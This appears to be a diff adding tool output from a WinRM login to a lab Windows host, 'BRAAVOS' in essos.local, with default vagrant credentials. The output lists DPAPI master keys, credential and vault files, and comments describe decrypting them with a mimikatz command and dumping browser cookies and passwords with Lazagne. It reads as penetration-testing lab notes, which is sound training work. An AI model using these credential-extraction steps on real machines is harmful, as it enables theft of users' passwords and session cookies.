@@ -1,0 +1,19 @@
+WINRM                    192.168.56.23   5985   BRAAVOS          [*] Windows 10 / Server 2016 Build 14393 (name:BRAAVOS) (domain:essos.local) 
+WINRM                    192.168.56.23   5985   BRAAVOS          [+] BRAAVOS\vagrant:vagrant (Pwn3d!)
+WINRM                    192.168.56.23   5985   BRAAVOS          [+] Executed command (shell type: powershell)
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-1904951505-1922564919-3906336094-1000
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\CREDHIST
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-1904951505-1922564919-3906336094-1000\25d5e3d3-917c-4ade-b588-d65d0079481b
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-1904951505-1922564919-3906336094-1000\b586df65-e464-4944-85e2-8929a42c0d7a
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-1904951505-1922564919-3906336094-1000\Preferred
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Local\Microsoft\Credentials\DFBE70A7E5CC19A398EBF1B96859CE5D
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Local\Microsoft\Vault\4BF4C442-9B8A-41A0-B380-DD4A704DDB28
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Local\Microsoft\Vault\UserProfileRoaming
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Local\Microsoft\Vault\4BF4C442-9B8A-41A0-B380-DD4A704DDB28\Policy.vpol
+WINRM                    192.168.56.23   5985   BRAAVOS              C:\Users\vagrant\AppData\Local\Microsoft\Vault\UserProfileRoaming\Latest.dat
+WINRM                    192.168.56.23   5985   BRAAVOS          # DPAPI decryption - requires the user's password OR the user's NTLM hash OR system-level access:
+WINRM                    192.168.56.23   5985   BRAAVOS          #   mimikatz dpapi::masterkey /in:<master-key> /password:<user-password>"
+WINRM                    192.168.56.23   5985   BRAAVOS          
+WINRM                    192.168.56.23   5985   BRAAVOS          #
+WINRM                    192.168.56.23   5985   BRAAVOS          # Chrome / Edge cookies + saved logins use AES-GCM with a DPAPI-wrapped key in 'Local State'.
+WINRM                    192.168.56.23   5985   BRAAVOS          # Lazagne automates the full chain - run as the user. NEVER as SYSTEM (different DPAPI scope).
